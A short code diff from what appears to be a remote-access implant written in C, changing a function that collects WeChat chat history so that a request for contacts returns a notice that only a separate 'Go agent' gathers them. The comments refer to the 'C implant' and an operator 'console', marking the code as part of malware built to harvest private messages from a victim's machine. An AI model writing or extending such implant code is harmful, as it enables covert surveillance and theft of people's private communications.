@@ -3048,6 +3048,29 @@ static char *do_wechat_history(const char *filter_json, DWORD *outlen) {
     if (!out) return NULL;
     out[0] = '\0';
 
+    /* Contact extraction is a Go-agent feature. Returning the message history for
+       a "filter":"contacts" request made the console parse it as an empty contact
+       list and report "no contacts found", which reads as if the address book were
+       empty rather than unsupported here. */
+    {
+        char contacts_filter[64] = {0};
+        if (!jstring(filter_json, "filter", contacts_filter, sizeof(contacts_filter))) {
+            contacts_filter[0] = '\0';
+        }
+        if (_stricmp(contacts_filter, "contacts") == 0) {
+            out[0] = '\0';
+            strcat_s(out, 65536, "=== wechat contacts ===\n");
+            if (nroots == 0) {
+                strcat_s(out, 65536, "(WeChat data directory not found or not on Windows)\n");
+            } else {
+                strcat_s(out, 65536, "(this C implant reads chat history only; collect contacts with a Go agent)\n");
+            }
+            strcat_s(out, 65536, "# total_contacts=0\n");
+            *outlen = (DWORD)strlen(out);
+            return out;
+        }
+    }
+
     strcat_s(out, 65536, "=== wechat history ===\n");
 
     if (nroots == 0) {
